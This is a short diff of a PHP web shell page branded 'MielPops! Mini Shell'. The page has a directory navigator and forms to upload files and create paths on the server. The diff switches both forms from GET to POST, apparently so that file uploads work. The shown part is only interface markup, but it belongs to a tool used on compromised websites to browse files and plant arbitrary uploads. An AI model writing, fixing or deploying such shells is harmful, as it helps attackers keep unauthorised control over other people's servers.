@@ -11,12 +11,12 @@ MielPops!
  Mini Shell <img src='data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" width="18" height="18"><rect fill-opacity="0"/></svg>' style="background-blend-mode:normal!important;background-clip:content-box!important;background-position:50% 50%!important;background-color:rgba(0,0,0,0)!important;background-image:var(--sf-img-1)!important;background-size:100% 100%!important;background-origin:content-box!important;background-repeat:no-repeat!important">
  </center></h1>
 <table width=700 border=0 cellpadding=3 cellspacing=1 align=center>
-<tbody><tr><td>Direktori : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/">/</a><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites">sites</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>"><?php echo FAKE_SITE_URL; ?></a>/<a href=#>www</a>/<tr><td><form enctype=multipart/form-data method=GET>
+<tbody><tr><td>Direktori : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/">/</a><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites">sites</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>"><?php echo FAKE_SITE_URL; ?></a>/<a href=#>www</a>/<tr><td><form enctype=multipart/form-data method=POST>
 Upload File : <input type=file name=file value>
 <input type=submit value=upload>
 </form>
 </tr>
-<tr><td><form enctype=multipart/form-data method=GET>
+<tr><td><form enctype=multipart/form-data method=POST>
 Create Path : <input type=text name=path_create value>
 <input type=submit value=create>
 </form></table><br><center></center><div id=content><table width=700 border=0 cellpadding=3 cellspacing=1 align=center>
